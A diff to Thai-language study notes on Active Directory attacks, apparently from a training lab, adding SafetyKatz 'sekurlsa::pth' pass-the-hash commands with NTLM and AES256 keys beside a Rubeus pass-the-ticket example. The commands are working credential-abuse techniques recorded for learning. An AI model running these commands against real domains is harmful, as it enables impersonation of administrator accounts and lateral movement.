@@ -39,6 +39,18 @@ Rubeus.exe asktgt /user:administrator /aes256:abc123... /opsec /createnetonly:C:
 
 > `/ptt` = Pass The Ticket คือเอา Ticket ใส่ memory เลย ไม่ต้องบันทึกไฟล์
 
+```powershell
+SafetyKatz.exe "sekurlsa::pth /user:administrator /domain:dollarcorp.moneycorp.local /aes256:<aes256keys> /run:cmd.exe" "exit"
+```
+
+```powershell
+SafetyKatz.exe "sekurlsa::pth /user:administrator /domain:dollarcorp.moneycorp.local /ntlm:af0686cc0ca8f04df42210c9ac980760 /run:cmd.exe" "exit"
+```
+
+```powershell
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "sekurlsa::pth /user:svcadmin /domain:dollarcorp.moneycorp.local /aes256:6366243a657a4ea04e406f1abc27f1ada358ccd0138ec5ca2835067719dc7011 /run:cmd.exe" "exit"
+```
+
 ---
 
 ## สรุปความต่าง
